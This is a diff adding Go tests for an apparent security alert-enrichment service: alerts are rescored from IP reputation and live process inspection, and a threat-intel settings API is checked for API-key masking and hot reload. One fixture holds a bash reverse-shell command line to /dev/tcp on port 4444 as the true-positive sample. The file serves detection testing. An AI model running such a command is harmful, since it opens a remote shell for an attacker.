@@ -1,0 +1,101 @@
+package main
+
+import (
+	"context"
+	"encoding/json"
+	"net/http"
+	"net/http/httptest"
+	"strings"
+	"testing"
+
+	"github.com/gin-gonic/gin"
+
+	"sentinel/pkg/server/enrichment"
+)
+
+func TestAlertEnrichment_RescoresLikelyFPAndLikelyTP(t *testing.T) {
+	store := NewAlertEnrichmentStore()
+
+	// Case 1: noisy Sigma rule on port 443 + known clean service IP -> likely_fp.
+	store.Ensure("a-fp", "e-1", "83dcd9f6-9ca8-4af7-a16e-a1c7a6b51871", "54.37.79.68", 443, 95)
+	enr := store.AttachIPReputation("a-fp", "e-1", &enrichment.IPReputation{
+		IP:            "54.37.79.68",
+		Score:         0,
+		Verdict:       "not_flagged",
+		CommonService: true,
+		Sources:       []string{"greynoise"},
+	})
+	if enr == nil {
+		t.Fatal("expected enrichment")
+	}
+	if enr.AdjustedScore != 55 {
+		t.Fatalf("expected adjusted score 55 (95 - 25 - 15), got %d", enr.AdjustedScore)
+	}
+	if enr.VerdictHint != "likely_fp" {
+		t.Fatalf("expected likely_fp, got %q", enr.VerdictHint)
+	}
+
+	// Case 2: live inspect_pid shows stdio socket + /dev/tcp/ -> likely_tp.
+	store.Ensure("a-tp", "e-2", "83dcd9f6-9ca8-4af7-a16e-a1c7a6b51871", "185.10.10.10", 4444, 60)
+	store.RegisterInspection("inspect_1", "a-tp", "e-2")
+	payload, _ := json.Marshal(ProcessInspectionResult{
+		PID:         1234,
+		Alive:       true,
+		Exe:         "/usr/bin/bash",
+		CommandLine: "bash -i >& /dev/tcp/185.10.10.10/4444 0>&1",
+		StdioSocket: true,
+	})
+	tp, ok := store.CompleteInspection("inspect_1", true, string(payload))
+	if !ok || tp == nil {
+		t.Fatal("expected completed inspection")
+	}
+	if tp.VerdictHint != "likely_tp" || tp.AdjustedScore != 100 {
+		t.Fatalf("expected likely_tp with score 100, got %s (%d)", tp.VerdictHint, tp.AdjustedScore)
+	}
+}
+
+func TestThreatIntelSettings_MasksKeysAndHotReloads(t *testing.T) {
+	gin.SetMode(gin.TestMode)
+	var reloadedSources []string
+	mgr := NewThreatIntelSettingsManager(context.Background(), nil, func(cfg *enrichment.ThreatIntelConfig) {
+		reloadedSources = cfg.EnabledSources()
+	})
+	srv := &Server{tiSettings: mgr}
+	r := gin.New()
+	api := r.Group("/api/v1")
+	registerThreatIntelSettingsRoutes(api, srv)
+
+	// PUT a new AbuseIPDB key.
+	body := `{"abuseipdb_api_key":"supersecretkey123456","abuseipdb_enabled":true,"rdap_enabled":true,"rdns_enabled":false}`
+	req := httptest.NewRequest(http.MethodPut, "/api/v1/settings/threat-intel", strings.NewReader(body))
+	req.Header.Set("Content-Type", "application/json")
+	rec := httptest.NewRecorder()
+	r.ServeHTTP(rec, req)
+	if rec.Code != http.StatusOK {
+		t.Fatalf("PUT failed: %d %s", rec.Code, rec.Body.String())
+	}
+	if strings.Contains(rec.Body.String(), "supersecretkey123456") {
+		t.Fatal("response leaked raw API key!")
+	}
+	if len(reloadedSources) != 1 || reloadedSources[0] != "abuseipdb" {
+		t.Fatalf("expected hot-reload with abuseipdb, got %v", reloadedSources)
+	}
+
+	// GET must return masked key and updated toggles.
+	reqGet := httptest.NewRequest(http.MethodGet, "/api/v1/settings/threat-intel", nil)
+	recGet := httptest.NewRecorder()
+	r.ServeHTTP(recGet, reqGet)
+	if recGet.Code != http.StatusOK {
+		t.Fatalf("GET failed: %d", recGet.Code)
+	}
+	var resp ThreatIntelSettingsResponse
+	if err := json.Unmarshal(recGet.Body.Bytes(), &resp); err != nil {
+		t.Fatalf("decode GET failed: %v", err)
+	}
+	if !resp.AbuseIPDBKeySet || resp.AbuseIPDBKeyMask != "supe...3456" {
+		t.Fatalf("unexpected mask: set=%v mask=%q", resp.AbuseIPDBKeySet, resp.AbuseIPDBKeyMask)
+	}
+	if resp.RDNSEnabled {
+		t.Fatal("expected rdns_enabled=false")
+	}
+}
